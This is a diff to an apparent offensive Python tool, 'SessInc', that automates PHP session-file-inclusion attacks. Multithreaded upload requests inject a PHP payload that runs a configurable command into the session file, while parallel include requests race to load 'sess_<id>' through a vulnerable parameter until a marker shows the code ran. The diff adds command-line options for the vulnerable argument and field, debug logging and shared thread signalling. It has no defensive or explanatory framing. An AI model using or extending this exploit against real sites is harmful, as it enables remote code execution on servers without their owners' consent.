@@ -4,6 +4,7 @@ import tomllib
 from copy import copy
 from datetime import datetime
 from importlib.metadata import PackageNotFoundError, version
+from logging import DEBUG
 from pathlib import Path
 from typing import Iterator
 
@@ -29,10 +30,11 @@ banner = rf"""
 http = exp.http.get_session(pool_size=25)
 log = exp.log.get_logger()
 
+event = threading.Event()
+
 
 def get_args() -> argparse.Namespace:
     """获取命令行参数"""
-    # TODO: 导入 config
     parser = exp.args.Parser()
     parser.add_argument(
         "--version",
@@ -41,6 +43,10 @@ def get_args() -> argparse.Namespace:
         action="version",
         version=f"SessInc v{__version__}",
     )
+    # TODO: 补充 help
+    parser.add_argument("--vuln-arg", "-va", help="")
+    parser.add_argument("--vuln-field", "-vf", help="")
+    parser.add_argument("--config", "-c", help="")
     parser.load_args(
         [
             exp.args.URL,
@@ -55,12 +61,11 @@ def get_args() -> argparse.Namespace:
 
 def upload(
     target: str,
-    event: threading.Event,
     file: UploadFile,
     keyword: str,
 ):
     """文件上传线程"""
-    payload = f"<?php echo '{keyword}';{config.session.command} ?>"
+    payload = f"<?php echo md5({keyword});{config.session.command} ?>"
 
     while event.is_set():
         try:
@@ -70,22 +75,24 @@ def upload(
                 files={"file": file.to_tuple()},
             )
         except Timeout:
-            log.warn("timeout")
+            log.warn(f"{target} - timeout (upload)")
             event.clear()
             reporter.timeout.add(target)
         except Exception as e:
-            log.error(f"error: {e}")
+            log.error(f"{target} - error (upload): {e}")
             event.clear()
             reporter.error.add(target)
 
 
 def include(
     target: str,
-    event: threading.Event,
     keyword: str,
     request_config: SessincConfig.Request,
 ):
     """文件包含线程"""
+    # TODO: 限制最大次数
+    keyword = exp.crypto.md5(keyword)
+
     while event.is_set():
         try:
             resp = http.request(
@@ -96,23 +103,28 @@ def include(
                 cookies=request_config.cookies,
                 data=request_config.data,
             )
+            log.debug(f"include response <{resp.status_code}>:\n{resp.text}")
             if keyword in resp.text and event.is_set():
                 event.clear()
                 log.ok("session 文件包含成功")
                 log.info(f"返回内容:\n{resp.text}")
                 reporter.success.add(target)
         except Timeout:
-            log.warn("timeout")
+            log.warn(f"{target} - timeout (include)")
             event.clear()
             reporter.timeout.add(target)
         except Exception as e:
-            log.error(f"error: {e}")
+            log.error(f"{target} - error (include): {e}")
             event.clear()
             reporter.error.add(target)
 
 
 def attack(target: URL):
+    log.info(f"start attack: {target}")
+
     sessid = exp.rand.rand_word(26)
+    log.debug(f"generate PHPSESSID: {sessid}")
+
     http.cookies.set("PHPSESSID", sessid)
 
     include_path = (Path(config.session.save_path) / f"sess_{sessid}").as_posix()
@@ -129,10 +141,9 @@ def attack(target: URL):
         case "data":
             request_config.data[vuln_arg] = include_path
 
-    event = threading.Event()
-    keyword = exp.rand.rand_word(12)
+    keyword = exp.rand.rand_digits(3)
     upload_file = UploadFile(
-        name="1.txt",
+        name=f"{exp.rand.rand_word(3)}",
         content=b"a" * 1024 * config.upload.size,
         type=ContentType.plain,
     )
@@ -142,7 +153,6 @@ def attack(target: URL):
         include,
         kwargs={
             "target": target.url,
-            "event": event,
             "keyword": keyword,
             "request_config": request_config,
         },
@@ -153,13 +163,13 @@ def attack(target: URL):
         upload,
         kwargs={
             "target": target.root.url,
-            "event": event,
             "file": upload_file,
             "keyword": keyword,
         },
         n=config.upload.threads,
     )
     # 启动线程并等待结束
+    event.set()
     (include_threads + upload_threads).run().join()
 
 
@@ -167,12 +177,24 @@ def main() -> None:
     args = get_args()
     exp.misc.show_banner(banner)
 
-    if not args.config:
-        log.error("需要指定配置文件位置")
+    if args.debug:
+        log.set_level(DEBUG)
+
+    if not args.vuln_arg and not args.config:
+        log.error("`--vuln-arg` or `--config` is necessary")
         return
 
-    with open(args.config, "rb") as file:
-        set_config(tomllib.load(file))
+    _config = {"vuln": {}}
+    if args.config:
+        with open(args.config, "rb") as file:
+            _config = tomllib.load(file)
+    if args.vuln_arg:
+        _config["vuln"]["arg"] = args.vuln_arg
+    if args.vuln_field:
+        _config["vuln"]["field"] = args.vuln_field
+    log.debug(f"{_config=}")
+
+    set_config(_config)
 
     if not args.no_report:
         report_path: Path = Path(
